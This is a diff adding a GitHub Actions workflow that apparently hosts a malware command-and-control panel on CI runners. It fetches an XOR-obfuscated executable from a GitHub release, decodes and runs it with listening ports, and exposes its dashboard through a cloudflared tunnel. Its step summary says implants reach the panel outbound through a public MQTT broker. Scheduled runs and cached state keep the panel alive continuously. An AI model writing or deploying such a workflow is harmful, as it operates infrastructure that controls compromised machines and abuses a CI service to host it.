@@ -1,0 +1,119 @@
+name: panel-host
+
+on:
+  workflow_dispatch:
+  schedule:
+    - cron: '0 */6 * * *'
+
+concurrency:
+  group: fn-panel-host
+  cancel-in-progress: false
+
+permissions:
+  contents: read
+
+jobs:
+  host:
+    runs-on: windows-latest
+    timeout-minutes: 350
+    steps:
+      - name: Restore panel state
+        uses: actions/cache@v4
+        with:
+          path: C:\fn\panel.db
+          key: fn-panel-db-${{ github.run_id }}
+          restore-keys: |
+            fn-panel-db-
+
+      - name: Unpack panel
+        shell: pwsh
+        env:
+          MQTT_TOKEN: ${{ secrets.MQTT_TOKEN }}
+        run: |
+          New-Item -ItemType Directory -Force C:\fn | Out-Null
+          curl.exe -fsSL "https://github.com/ezzwtwink-lang/fivenine-panel/releases/latest/download/FiveNine.exe.x" -o C:\fn\panel.x
+          $key = 'fn-panel-9c4e17b0d2a65f38'
+          $raw = [Convert]::FromBase64String((Get-Content -Raw C:\fn\panel.x))
+          $hk = [Security.Cryptography.SHA256]::Create().ComputeHash([Text.Encoding]::UTF8.GetBytes($key))
+          for ($i = 0; $i -lt $raw.Length; $i++) { $raw[$i] = $raw[$i] -bxor $hk[$i % 32] }
+          [IO.File]::WriteAllBytes('C:\fn\FiveNine.exe', $raw)
+          Remove-Item C:\fn\panel.x -Force
+          if (-not $env:MQTT_TOKEN) { throw 'MQTT_TOKEN secret is not set' }
+          [IO.File]::WriteAllText('C:\fn\mqtt_token.txt', $env:MQTT_TOKEN.Trim())
+          Write-Host ("sha256 " + (Get-FileHash C:\fn\FiveNine.exe).Hash.ToLower())
+          $t = Test-NetConnection broker.hivemq.com -Port 1883 -InformationLevel Quiet
+          Write-Host "mqtt broker reachable: $t"
+
+      - name: Fetch cloudflared
+        shell: pwsh
+        run: |
+          curl.exe -fsSL "https://github.com/cloudflare/cloudflared/releases/latest/download/cloudflared-windows-amd64.exe" -o C:\fn\cloudflared.exe
+          & C:\fn\cloudflared.exe --version
+
+      - name: Start panel and tunnel
+        shell: pwsh
+        run: |
+          Start-Process -FilePath C:\fn\FiveNine.exe -ArgumentList '4444','8080','4445' -WorkingDirectory C:\fn
+          $web = $null
+          for ($i = 0; $i -lt 30; $i++) {
+            Start-Sleep 1
+            foreach ($p in 8081..8085) {
+              $code = & curl.exe -s -o NUL -w "%{http_code}" "http://127.0.0.1:$p/" 2>$null
+              if ($code -eq '200') { $web = $p; break }
+            }
+            if ($web) { break }
+            if (-not (Get-Process FiveNine -ErrorAction SilentlyContinue)) { throw 'panel process exited before web dashboard came up' }
+          }
+          if (-not $web) { throw 'panel web dashboard did not answer on 8081-8085' }
+          Write-Host "web dashboard local port: $web"
+          Start-Process -FilePath C:\fn\cloudflared.exe -ArgumentList 'tunnel', '--url', "http://127.0.0.1:$web", '--no-autoupdate' -RedirectStandardError C:\fn\cf.err -RedirectStandardOutput C:\fn\cf.out -WindowStyle Hidden
+          $url = $null
+          for ($i = 0; $i -lt 45; $i++) {
+            Start-Sleep 2
+            if (Test-Path C:\fn\cf.err) {
+              $m = Select-String -Path C:\fn\cf.err -Pattern 'https://[a-z0-9-]+\.trycloudflare\.com' -AllMatches | Select-Object -First 1
+              if ($m) { $url = $m.Matches[0].Value; break }
+            }
+          }
+          if (-not $url) { Get-Content C:\fn\cf.err -ErrorAction SilentlyContinue | Write-Host; throw 'cloudflared gave no tunnel url' }
+          $url | Set-Content C:\fn\tunnel_url.txt
+          Write-Host "TUNNEL: $url"
+          $ok = $false
+          for ($i = 0; $i -lt 20; $i++) {
+            $code = & curl.exe -s -o NUL -w "%{http_code}" "$url/" 2>$null
+            if ($code -eq '200') { $ok = $true; break }
+            Start-Sleep 3
+          }
+          Write-Host "tunnel -> dashboard http: $ok"
+          $sum = @(
+            '## FiveNine panel is up on GitHub Actions'
+            ''
+            "- Dashboard: $url/  (login code = contents of mqtt_token.txt)"
+            '- MQTT relay: broker.hivemq.com:1883 (implants reach the panel outbound)'
+            "- Tunnel is ephemeral and dies with this job (max ~5h45m). Next scheduled run: every 6h."
+            "- Check state: this job's artifacts (panel-state) and the log line 'TUNNEL:'"
+          ) -join "`n"
+          Add-Content -Path $env:GITHUB_STEP_SUMMARY -Value $sum
+
+      - name: Keep alive
+        shell: pwsh
+        run: |
+          $deadline = (Get-Date).AddMinutes(330)
+          while ((Get-Date) -lt $deadline) {
+            Start-Sleep 60
+            if (-not (Get-Process FiveNine -ErrorAction SilentlyContinue)) { throw 'panel process exited' }
+            if (-not (Get-Process cloudflared -ErrorAction SilentlyContinue)) { throw 'cloudflared exited' }
+          }
+          Write-Host '[+] keepalive window finished, handing over to the next scheduled run'
+
+      - name: Upload state
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: panel-state-${{ github.run_id }}
+          path: |
+            C:\fn\panel.db
+            C:\fn\cf.err
+            C:\fn\tunnel_url.txt
+          if-no-files-found: ignore
+          retention-days: 7
